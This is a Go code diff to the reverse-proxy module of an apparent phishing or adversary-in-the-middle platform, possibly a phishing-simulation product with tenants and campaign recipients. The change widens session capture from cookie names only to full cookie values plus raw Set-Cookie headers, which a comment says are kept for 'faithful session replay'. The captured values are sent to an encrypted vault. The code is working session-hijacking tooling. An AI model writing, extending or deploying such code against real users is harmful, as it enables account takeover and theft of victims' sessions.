@@ -27,13 +27,18 @@ const (
 )
 
 // CaptureSink records one proxy capture event through the orchestrator's
-// existing names-only ingest boundary (source="proxy"). kind is "creds" or
-// "session"; token attributes the event to a campaign recipient. payload carries
-// field/cookie NAME->value pairs; VALUES are stripped at ingest and never
-// persisted — the proxy never widens that boundary. provenance carries
-// proxy-authored, non-victim metadata merged into the event AFTER sanitization
-// (e.g. clone_snapshot_hash); it never contains captured values. A nil sink
-// disables capture (the proxy still forwards traffic).
+// ingest boundary (source="proxy"). kind is "creds" or "session"; token
+// attributes the event to a campaign recipient. payload carries field/cookie
+// name->value pairs (and, for session captures, the raw Set-Cookie headers of
+// the hijacked cookies). The proxy is policy-blind: it always ships values,
+// and the ORCHESTRATOR decides their fate — sanitizeEnginePayload strips them
+// from the names-only event, and when the tenant policy is full_capture the
+// ingest additionally stores the full payload AES-256-GCM-encrypted in the
+// capture vault (M12, ADR-0003). Values exist only in process memory and on
+// the callback wire; they are never logged and never persisted unencrypted.
+// provenance carries proxy-authored, non-victim metadata merged into the event
+// AFTER sanitization (e.g. clone_snapshot_hash); it never contains captured
+// values. A nil sink disables capture (the proxy still forwards traffic).
 type CaptureSink interface {
 	Capture(ctx context.Context, kind, token string, payload, provenance map[string]any, ts time.Time)
 }
@@ -296,7 +301,10 @@ func (in *Instance) provenance() map[string]any {
 
 // modifyResponse evaluates the session success indicators against the upstream
 // response and, on a match, records a session_hijacked event carrying the
-// hijacked cookie NAMES (never values) and the non-secret upstream host.
+// hijacked cookie name->value pairs plus the raw Set-Cookie headers of those
+// cookies, and the non-secret upstream host. The proxy stays policy-blind:
+// values are stripped at ingest for capture_only tenants, and vaulted
+// encrypted there for full_capture tenants (M12, ADR-0003).
 func (in *Instance) modifyResponse(resp *http.Response) error {
 	if in.sink == nil {
 		return nil
@@ -309,9 +317,17 @@ func (in *Instance) modifyResponse(resp *http.Response) error {
 		return nil
 	}
 	cookieNames := in.hijackedCookieNames(resp)
-	payload := map[string]any{"cookies": namesToMap(cookieNames)}
+	cookieVals := responseCookieValues(resp)
+	cookies := make(map[string]string, len(cookieNames))
+	for _, name := range cookieNames {
+		cookies[name] = cookieVals[name] // "" when the cookie was not set on this response
+	}
+	payload := map[string]any{"cookies": cookies}
 	if host := in.compiled.Upstream.Host; host != "" {
 		payload["host"] = host
+	}
+	if raws := rawSetCookies(resp, cookieNames); len(raws) > 0 {
+		payload["set_cookie"] = raws
 	}
 	in.sink.Capture(resp.Request.Context(), KindSession, token, payload, in.provenance(), time.Now().UTC())
 	return nil
@@ -406,14 +422,37 @@ func splitCookie(sc string) (name, value string, ok bool) {
 	return name, strings.TrimSpace(rest), name != ""
 }
 
-// namesToMap turns a list of names into a name->"" map so the ingest sanitizer
-// (which reduces a name->value map to sorted names) records names only.
-func namesToMap(names []string) map[string]string {
-	m := make(map[string]string, len(names))
-	for _, n := range names {
-		m[n] = ""
+// responseCookieValues collects the Set-Cookie name->value pairs on a
+// response (first occurrence wins, mirroring how the hijacked session cookies
+// this proxy tracks resolve in a browser).
+func responseCookieValues(resp *http.Response) map[string]string {
+	out := map[string]string{}
+	for _, sc := range resp.Header.Values("Set-Cookie") {
+		if name, value, ok := splitCookie(sc); ok {
+			if _, seen := out[name]; !seen {
+				out[name] = value
+			}
+		}
 	}
-	return m
+	return out
+}
+
+// rawSetCookies returns the raw Set-Cookie header values whose cookie name is
+// one of want (the hijacked session cookies), preserving header order so the
+// vault keeps the full cookie attributes (Path, Domain, Secure, HttpOnly,
+// SameSite, Expires) needed for faithful session replay.
+func rawSetCookies(resp *http.Response, want []string) []string {
+	set := make(map[string]bool, len(want))
+	for _, n := range want {
+		set[n] = true
+	}
+	out := make([]string, 0)
+	for _, sc := range resp.Header.Values("Set-Cookie") {
+		if name, _, ok := splitCookie(sc); ok && set[name] {
+			out = append(out, sc)
+		}
+	}
+	return out
 }
 
 // parseBodyFields extracts a flat lowercased name->value map from urlencoded or
